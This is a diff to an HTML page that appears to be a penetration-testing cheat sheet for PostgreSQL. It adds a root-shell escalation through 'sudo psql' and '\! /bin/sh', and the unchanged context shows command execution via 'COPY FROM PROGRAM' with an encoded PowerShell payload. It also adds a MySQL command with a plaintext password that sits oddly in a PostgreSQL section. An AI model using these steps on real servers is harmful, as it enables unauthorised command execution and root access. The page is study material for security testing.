@@ -28,7 +28,10 @@
             <ul>
                 <p>Login into PostgreSQL</p>
                 <pre><code class="language-bash">psql -h 192.168.147.60 -p 5432 -U postgres</code></pre>
-                
+                <p>In case you are in shell which is not treated as terminal we can append the queries directly</p>
+                <pre><code class="language-bash">mysql -u root -p'7NVLVTDGJ38HM2TQ' -D froxlor -e "SELECT * FROM users;"</code></pre>
+                <p>In case you are trying to login with an interactive shell and it's also giving you problems we could disable the pager</p>
+                <pre><code class="language-bash">\pset pager off</code></pre>
                 <p>Show databases</p>
                 <pre><code class="language-bash">postgres=# \l</code></pre>
                 <p>Select database</p>
@@ -51,7 +54,7 @@ admin:password</code></pre>
                 </ul>
             </ul>
 
-            <h3>Exploitation</h3>
+            <h2>Exploitation</h2>
             <ul>
                 <p>All these steps can only be performed if you are a superuser.</p>
                 <h4>Reading files</h4>
@@ -74,7 +77,13 @@ CREATE TABLE cmd_exec(cmd_output text);
 COPY cmd_exec FROM PROGRAM 'cmd.exe /c powershell.exe -e BASE64_HERE';</code></pre>
             </ul>
 
-
+            <h2>Privilege Escalation</h2>
+            <ul>
+                <p>In case you found that you are able to run psql as root we can do the following to obtain a shell as root</p>
+                 <pre><code class="language-plsql">sudo psql --host=127.0.0.1 -U postgres
+\! /bin/sh
+#Now you are root, type whoami to prove it</code></pre>
+            </ul>
 </ul>    
         </div>
     </div>
